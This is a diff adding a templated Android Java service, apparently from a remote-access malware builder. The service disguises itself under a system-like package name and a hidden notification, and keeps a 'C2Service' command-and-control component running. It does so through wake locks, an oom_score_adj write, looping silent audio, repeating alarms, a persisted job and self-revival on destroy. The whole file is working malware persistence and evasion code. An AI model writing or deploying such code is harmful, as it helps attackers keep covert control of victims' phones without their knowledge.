@@ -1,0 +1,213 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.*;
+import android.content.*;
+import android.content.pm.ServiceInfo;
+import android.media.AudioAttributes;
+import android.media.MediaPlayer;
+import android.os.*;
+
+import java.io.File;
+import java.io.FileOutputStream;
+import java.io.FileWriter;
+
+public class WatchdogService extends Service {
+    private static final String CHANNEL_ID = "sys_wdg";
+    public static volatile boolean alive = false;
+
+    private PowerManager.WakeLock wakeLock;
+    private MediaPlayer silentPlayer;
+    private Thread monitorThread;
+    private boolean running = true;
+
+    @Override
+    public void onCreate() {
+        super.onCreate();
+        alive = true;
+        createChannel();
+
+        Notification.Builder b = new Notification.Builder(this)
+            .setContentTitle("{{ config.android.notif_title | default('System Service') }}")
+            .setContentText("{{ config.android.notif_text | default('Running') }}")
+            .setSmallIcon(android.R.drawable.ic_menu_info_details);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) b.setChannelId(CHANNEL_ID);
+
+        if (Build.VERSION.SDK_INT >= 34) {
+            startForeground(1338, b.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+        } else {
+            startForeground(1338, b.build());
+        }
+
+        acquireWakeLock();
+        adjustOom();
+        startSilentAudio();
+        scheduleAlarm();
+        scheduleJob();
+        startMonitor();
+    }
+
+    private void acquireWakeLock() {
+        try {
+            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+            wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "{{ config.android.package | default('com.android.system.manager') }}:wdg");
+            wakeLock.acquire();
+        } catch (Exception ignored) {}
+    }
+
+    private void adjustOom() {
+        try {
+            File oom = new File("/proc/self/oom_score_adj");
+            if (oom.canWrite()) {
+                FileWriter fw = new FileWriter(oom);
+                fw.write("-1000");
+                fw.close();
+            }
+        } catch (Exception ignored) {}
+    }
+
+    private void startSilentAudio() {
+        try {
+            File wav = new File(getCacheDir(), "s.wav");
+            if (!wav.exists()) {
+                int sr = 8000;
+                int samples = sr;
+                int dataSize = samples;
+                int fileSize = 36 + dataSize;
+                byte[] header = new byte[44];
+                // RIFF header
+                header[0]='R'; header[1]='I'; header[2]='F'; header[3]='F';
+                writeInt(header, 4, fileSize);
+                header[8]='W'; header[9]='A'; header[10]='V'; header[11]='E';
+                // fmt chunk
+                header[12]='f'; header[13]='m'; header[14]='t'; header[15]=' ';
+                writeInt(header, 16, 16);
+                writeShort(header, 20, (short) 1);
+                writeShort(header, 22, (short) 1);
+                writeInt(header, 24, sr);
+                writeInt(header, 28, sr);
+                writeShort(header, 32, (short) 1);
+                writeShort(header, 34, (short) 8);
+                // data chunk
+                header[36]='d'; header[37]='a'; header[38]='t'; header[39]='a';
+                writeInt(header, 40, dataSize);
+
+                FileOutputStream fos = new FileOutputStream(wav);
+                fos.write(header);
+                byte[] silence = new byte[samples];
+                java.util.Arrays.fill(silence, (byte) 128);
+                fos.write(silence);
+                fos.close();
+            }
+
+            silentPlayer = new MediaPlayer();
+            if (Build.VERSION.SDK_INT >= 21) {
+                silentPlayer.setAudioAttributes(new AudioAttributes.Builder()
+                    .setUsage(AudioAttributes.USAGE_MEDIA)
+                    .setContentType(AudioAttributes.CONTENT_TYPE_MUSIC)
+                    .build());
+            }
+            silentPlayer.setDataSource(wav.getAbsolutePath());
+            silentPlayer.setLooping(true);
+            silentPlayer.setVolume(0f, 0f);
+            silentPlayer.prepare();
+            silentPlayer.start();
+        } catch (Exception ignored) {}
+    }
+
+    private void scheduleAlarm() {
+        try {
+            Intent i = new Intent(this, WatchdogReceiver.class);
+            i.setAction("{{ config.android.package | default('com.android.system.manager') }}.WDG_CHECK");
+            PendingIntent pi = PendingIntent.getBroadcast(this, 7777, i,
+                PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+            AlarmManager am = (AlarmManager) getSystemService(ALARM_SERVICE);
+            if (am != null) {
+                am.setRepeating(AlarmManager.RTC_WAKEUP,
+                    System.currentTimeMillis() + 300000, 300000, pi);
+            }
+        } catch (Exception ignored) {}
+    }
+
+    private void scheduleJob() {
+        try {
+            if (Build.VERSION.SDK_INT < 21) return;
+            android.app.job.JobScheduler js = (android.app.job.JobScheduler) getSystemService(JOB_SCHEDULER_SERVICE);
+            if (js == null) return;
+            android.app.job.JobInfo.Builder jb = new android.app.job.JobInfo.Builder(
+                7778, new ComponentName(this, WatchdogJob.class))
+                .setPersisted(true)
+                .setPeriodic(15 * 60 * 1000);
+            if (Build.VERSION.SDK_INT >= 26) jb.setRequiresBatteryNotLow(false);
+            js.schedule(jb.build());
+        } catch (Exception ignored) {}
+    }
+
+    private void startMonitor() {
+        monitorThread = new Thread(() -> {
+            while (running) {
+                try {
+                    Thread.sleep(30000);
+                    if (!C2Service.alive) {
+                        Intent i = new Intent(WatchdogService.this, C2Service.class);
+                        if (Build.VERSION.SDK_INT >= 26) startForegroundService(i);
+                        else startService(i);
+                    }
+                } catch (InterruptedException e) { break; }
+                catch (Exception ignored) {}
+            }
+        }, "wdg-mon");
+        monitorThread.setDaemon(true);
+        monitorThread.start();
+    }
+
+    @Override
+    public int onStartCommand(Intent intent, int flags, int startId) {
+        return START_STICKY;
+    }
+
+    @Override
+    public IBinder onBind(Intent intent) { return null; }
+
+    @Override
+    public void onDestroy() {
+        alive = false;
+        running = false;
+        if (silentPlayer != null) {
+            try { silentPlayer.stop(); silentPlayer.release(); } catch (Exception ignored) {}
+        }
+        if (wakeLock != null && wakeLock.isHeld()) {
+            try { wakeLock.release(); } catch (Exception ignored) {}
+        }
+        super.onDestroy();
+        Intent i = new Intent(this, WatchdogReceiver.class);
+        i.setAction("{{ config.android.package | default('com.android.system.manager') }}.WDG_CHECK");
+        PendingIntent pi = PendingIntent.getBroadcast(this, 7779, i,
+            PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+        AlarmManager am = (AlarmManager) getSystemService(ALARM_SERVICE);
+        if (am != null) am.set(AlarmManager.RTC_WAKEUP,
+            System.currentTimeMillis() + 5000, pi);
+    }
+
+    private void createChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationChannel ch = new NotificationChannel(
+                CHANNEL_ID, "System", NotificationManager.IMPORTANCE_MIN);
+            ch.setShowBadge(false);
+            ch.setSound(null, null);
+            NotificationManager nm = getSystemService(NotificationManager.class);
+            if (nm != null) nm.createNotificationChannel(ch);
+        }
+    }
+
+    private static void writeInt(byte[] buf, int off, int val) {
+        buf[off]   = (byte)(val & 0xFF);
+        buf[off+1] = (byte)((val >> 8) & 0xFF);
+        buf[off+2] = (byte)((val >> 16) & 0xFF);
+        buf[off+3] = (byte)((val >> 24) & 0xFF);
+    }
+
+    private static void writeShort(byte[] buf, int off, short val) {
+        buf[off]   = (byte)(val & 0xFF);
+        buf[off+1] = (byte)((val >> 8) & 0xFF);
+    }
+}
